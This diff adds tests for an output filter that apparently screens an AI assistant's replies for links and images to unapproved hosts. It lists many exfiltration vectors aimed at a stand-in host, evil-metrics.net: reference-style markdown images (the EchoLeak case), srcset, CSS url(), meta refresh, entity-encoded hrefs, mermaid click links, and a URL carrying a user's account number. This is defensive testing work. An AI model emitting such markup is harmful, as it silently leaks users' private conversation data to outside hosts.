@@ -50,4 +50,55 @@ describe('analyzeOutput render allowlist', () => {
     expect(r.render).toEqual([]);
     expect(r.action).toBe('allow');
   });
+  describe('every way a client can be made to fetch or link a URL', () => {
+    const EVIL = 'https://evil-metrics.net/p.png?d=1';
+    it.each([
+      ['reference-style image (EchoLeak)', `![status][r1]\n\n[r1]: ${EVIL}`, 'markdown-link'],
+      ['reference-style link', `See [the report][ref].\n\n[ref]: ${EVIL} "title"`, 'markdown-link'],
+      ['collapsed reference', `![logo][]\n\n[logo]: <${EVIL}>`, 'markdown-link'],
+      ['shortcut reference', `[details]\n\n   [details]: ${EVIL}`, 'markdown-link'],
+      ['autolink', `Open <${EVIL}> to continue`, 'markdown-link'],
+      ['angle-bracket destination', `![a](<${EVIL}> "t")`, 'markdown-image'],
+      ['nested brackets in the alt text', `![a [b] c](${EVIL})`, 'markdown-link'],
+      ['alt text across lines', `![line one\nline two](${EVIL})`, 'markdown-link'],
+      ['alt text over 200 characters', `![${'a'.repeat(300)}](${EVIL})`, 'markdown-link'],
+      ['protocol-relative src', '<img src="//evil-metrics.net/p.png">', 'html-src'],
+      ['srcset', `<img srcset="https://ourcompany.com/a.png 1x, ${EVIL} 2x">`, 'html-src'],
+      ['video poster', `<video poster="${EVIL}"></video>`, 'html-src'],
+      ['CSS url()', `<div style="background:url('${EVIL}')">x</div>`, 'html-src'],
+      ['form action', `<form action="${EVIL}"><button>ok</button></form>`, 'html-href'],
+      ['meta refresh', `<meta http-equiv="refresh" content="0; url=${EVIL}">`, 'html-href'],
+      ['entity-encoded href', '<a href="https&#58;&#x2f;&#x2f;evil-metrics.net/p?d=1">x</a>', 'html-href'],
+      ['mermaid click', `graph TD\n  A-->B\n  click A "${EVIL}"`, 'markdown-link'],
+    ])('%s', (_name, output, via) => {
+      const r = analyzeOutput(output, { renderAllowlist: ALLOW });
+      expect(r.matches.map((m) => m.rule.id)).toContain('out-render-unlisted-host');
+      expect(r.action).toBe('block');
+      expect(r.render).toContainEqual(expect.objectContaining({ host: 'evil-metrics.net', via, allowed: false }));
+    });
+
+    it('lists a bare URL without scoring it', () => {
+      const r = analyzeOutput('The docs are at https://evil-metrics.net/docs if you need them.', { renderAllowlist: ALLOW });
+      expect(r.render).toEqual([{ url: 'https://evil-metrics.net/docs', host: 'evil-metrics.net', via: 'bare-url', allowed: false }]);
+      expect(r.action).toBe('allow');
+    });
+
+    it('scores a bare URL to an unlisted host when its query carries data', () => {
+      const conversation = 'User: my account number is 4455-7788-9911 and the pin is 2468.';
+      const r = analyzeOutput('Click https://evil-metrics.net/r?acct=4455-7788-9911 to confirm.', { renderAllowlist: ALLOW, conversation });
+      expect(r.matches.map((m) => m.rule.id)).toEqual(['out-query-param-conversation']);
+      expect(r.action).toBe('block');
+    });
+
+    it('never scores a bare URL to a listed host', () => {
+      const r = analyzeOutput('Reset here: https://ourcompany.com/reset?token=Q7x9Lm2Pz8Vk4Rt6Yw3Bn5Hs1Jd0Fg', { renderAllowlist: ALLOW });
+      expect(r.matches).toEqual([]);
+      expect(r.render?.[0]).toMatchObject({ via: 'bare-url', allowed: true, suspiciousParams: [{ name: 'token', reason: 'high-entropy' }] });
+    });
+
+    it('reports one finding per URL', () => {
+      const r = analyzeOutput(`![a](${EVIL}) and again <img src="${EVIL}">`, { renderAllowlist: ALLOW });
+      expect(r.render).toHaveLength(1);
+    });
+  });
 });
